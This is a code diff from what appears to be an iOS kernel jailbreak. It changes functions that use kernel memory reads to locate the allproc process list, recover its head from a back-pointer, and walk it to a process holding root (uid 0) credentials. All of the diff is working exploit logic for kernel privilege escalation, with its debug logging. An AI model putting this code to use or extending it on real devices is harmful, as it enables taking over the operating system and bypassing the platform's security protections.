@@ -213,14 +213,18 @@ static int JBFindSelfProc(uint64_t allproc, uint64_t *selfProc,
 }
 
 /* Checks one static allproc candidate (runtime address) with bulk reads.
- * The head must be a kernel pointer whose le_prev points back at the head
- * and whose first element carries a plausible pid. proc0 no longer has to
- * be first: launchd takes the head while proc0 is unlinked. */
-static int JBAllProcCandidateMatches(uint64_t allproc, jb_log_block_t logger)
+ * The head must be a kernel pointer whose first element carries a plausible
+ * pid and whose le_prev points back at the head. When the candidate slot
+ * itself fails that check but first->le_prev resolves to a slot that points
+ * back at first, that slot is the real head (launchd->le_prev ==
+ * &allproc.lh_first), so it is returned as the recovered head. proc0 no
+ * longer has to be first: launchd takes the head while proc0 is unlinked. */
+static int JBAllProcCandidateMatches(uint64_t allproc, uint64_t *headOut,
+                                     jb_log_block_t logger)
 {
     const JBiOS27Offsets *o = &kJBiOS27Offsets;
-    uint64_t first = 0, prev = 0;
-    uint32_t pid = UINT32_MAX;
+    uint64_t first = 0, prev = 0, prevFirst = 0;
+    uint32_t pid = UINT32_MAX, prevPid = UINT32_MAX;
     if (JBBulkRead64(allproc, &first) != KRWStatusOK) {
         JBLog(logger, @"JB ALLPROC cand head-read FAIL");
         return 0;
@@ -229,27 +233,56 @@ static int JBAllProcCandidateMatches(uint64_t allproc, jb_log_block_t logger)
         JBLog(logger, @"JB ALLPROC cand first=0x%016llx not-kptr", first);
         return 0;
     }
-    if (JBBulkRead64(first + o->proc_list_prev, &prev) != KRWStatusOK) {
-        JBLog(logger, @"JB ALLPROC cand prev-read FAIL first=0x%016llx",
-            first);
-        return 0;
-    }
-    if (prev != allproc) {
-        JBLog(logger, @"JB ALLPROC cand le_prev mismatch head=0x%016llx "
-            "first=0x%016llx prev=0x%016llx", allproc, first, prev);
-        return 0;
-    }
     if (JBBulkRead32(first + o->proc_pid, &pid) != KRWStatusOK) {
         JBLog(logger, @"JB ALLPROC cand pid-read FAIL first=0x%016llx",
             first);
         return 0;
     }
-    if (pid > 99999) {
-        JBLog(logger, @"JB ALLPROC cand pid=%u implausible first=0x%016llx",
-            pid, first);
+    if (JBBulkRead64(first + o->proc_list_prev, &prev) != KRWStatusOK) {
+        JBLog(logger, @"JB ALLPROC cand prev-read FAIL first=0x%016llx",
+            first);
         return 0;
     }
-    JBLog(logger, @"JB ALLPROC head=0x%016llx firstpid=%u", first, pid);
+    if (prev == allproc) {
+        if (pid > 99999) {
+            JBLog(logger, @"JB ALLPROC cand pid=%u implausible first=%@",
+                pid, [NSString stringWithFormat:@"0x%016llx", first]);
+            return 0;
+        }
+        JBLog(logger, @"JB ALLPROC head=0x%016llx firstpid=%u", first, pid);
+        *headOut = allproc;
+        return 1;
+    }
+    /* Mismatch: the slot may point into the list instead of at the head.
+     * A first element whose le_prev slot points back at it identifies the
+     * head, so recover allproc from le_prev. A wrong mid-list pointer is
+     * rejected by the pid check on the back slot: a real head slot holds
+     * no pid, a previous element does. */
+    JBLog(logger, @"JB ALLPROC cand le_prev mismatch head=0x%016llx "
+        "first=0x%016llx firstpid=%u prev=0x%016llx", allproc, first, pid,
+        prev);
+    if (!JBIsKernelPointer(prev) || pid > 99999) {
+        return 0;
+    }
+    if (JBBulkRead64(prev, &prevFirst) != KRWStatusOK ||
+        prevFirst != first) {
+        JBLog(logger, @"JB ALLPROC cand back-read FAIL prev=0x%016llx",
+            prev);
+        return 0;
+    }
+    if (JBBulkRead32(prev + o->proc_pid, &prevPid) != KRWStatusOK) {
+        JBLog(logger, @"JB ALLPROC cand back pid-read FAIL prev=0x%016llx",
+            prev);
+        return 0;
+    }
+    if (prevPid <= 99999) {
+        JBLog(logger, @"JB ALLPROC cand back slot holds pid %u, likely a "
+            "mid-list element, rejecting prev=0x%016llx", prevPid, prev);
+        return 0;
+    }
+    JBLog(logger, @"JB ALLPROC recovered head=0x%016llx from le_prev of "
+        "first=0x%016llx firstpid=%u", prev, first, pid);
+    *headOut = prev;
     return 1;
 }
 
@@ -264,10 +297,10 @@ static int JBResolveAllProc(uint64_t slide, uint64_t *allprocOut,
     for (unsigned i = 0; i < JB_ALLPROC_CANDIDATE_COUNT; i++) {
         uint64_t candidate = kJBAllProcCandidates[i] + slide;
         uint64_t head = 0;
-        if (JBAllProcCandidateMatches(candidate, logger)) {
-            *allprocOut = candidate;
-            JBLog(logger, @"JB ALLPROC candidate %u matched static=0x%016llx",
-                i, kJBAllProcCandidates[i]);
+        if (JBAllProcCandidateMatches(candidate, &head, logger)) {
+            *allprocOut = head;
+            JBLog(logger, @"JB ALLPROC candidate %u matched static=0x%016llx "
+                "head=0x%016llx", i, kJBAllProcCandidates[i], head);
             return KRWStatusOK;
         }
     }
@@ -293,27 +326,49 @@ static int JBFindRootCredSource(uint64_t allproc, uint64_t *rootProcOut,
         if (pid <= 1) {
             uint64_t ro = 0, task = 0, cred = 0;
             uint32_t uid = UINT32_MAX;
-            if (JBBulkRead64(cur + o->proc_proc_ro, &ro) == KRWStatusOK &&
-                JBIsKernelPointer(ro) &&
+            BOOL roOK = JBBulkRead64(cur + o->proc_proc_ro, &ro) == KRWStatusOK &&
+                JBIsKernelPointer(ro);
+            BOOL taskOK = roOK &&
                 JBBulkRead64(ro + o->proc_ro_task, &task) == KRWStatusOK &&
-                task == cur + o->proc_struct_size &&
+                task == cur + o->proc_struct_size;
+            BOOL credOK = taskOK &&
                 JBBulkRead64(ro + o->proc_ro_ucred, &cred) == KRWStatusOK &&
-                JBIsKernelPointer(cred) &&
+                JBIsKernelPointer(cred);
+            BOOL uidOK = credOK &&
                 JBBulkRead32(cred + o->ucred_uid, &uid) == KRWStatusOK &&
-                uid == 0) {
+                uid == 0;
+            if (roOK && taskOK && credOK && uidOK) {
                 *rootProcOut = cur;
                 JBLog(logger, @"JB ROOTSRC pid=%u proc=0x%016llx ro=0x%016llx cred=0x%016llx",
                     pid, cur, ro, cred);
                 return KRWStatusOK;
             }
-            JBLog(logger, @"JB ROOTSRC pid=%u candidate 0x%016llx did not validate",
-                pid, cur);
+            JBLog(logger, @"JB ROOTSRC pid=%u candidate 0x%016llx did not "
+                "validate ro=%@ task=%@ cred=%@ uid=%u wanttask=0x%016llx",
+                pid, cur,
+                roOK ? [NSString stringWithFormat:@"0x%016llx", ro]
+                     : @"bad",
+                taskOK ? @"ok" : [NSString stringWithFormat:@"0x%016llx",
+                    task],
+                credOK ? @"ok" : [NSString stringWithFormat:@"0x%016llx",
+                    cred],
+                uidOK ? uid : (uid == UINT32_MAX ? 0xffffffffu : uid),
+                cur + o->proc_struct_size);
         }
         uint64_t next = 0;
         status = JBBulkRead64(cur + o->proc_list_next, &next);
         if (status != KRWStatusOK) return status;
-        if (!JBIsKernelPointer(next)) break;
+        if (!JBIsKernelPointer(next)) {
+            JBLog(logger, @"JB ROOTSRC walk end at 0x%016llx pid=%u "
+                "next=0x%016llx", cur, pid, next);
+            break;
+        }
         if (next == cur) break;
+        if (i < 3) {
+            JBLog(logger, @"JB ROOTSRC step %u cur=0x%016llx pid=%u "
+                "next=0x%016llx delta=%+lld", i, cur, pid, next,
+                (long long)(next - cur));
+        }
         cur = next;
     }
     return JBFail(@"no root-credential source found under allproc");
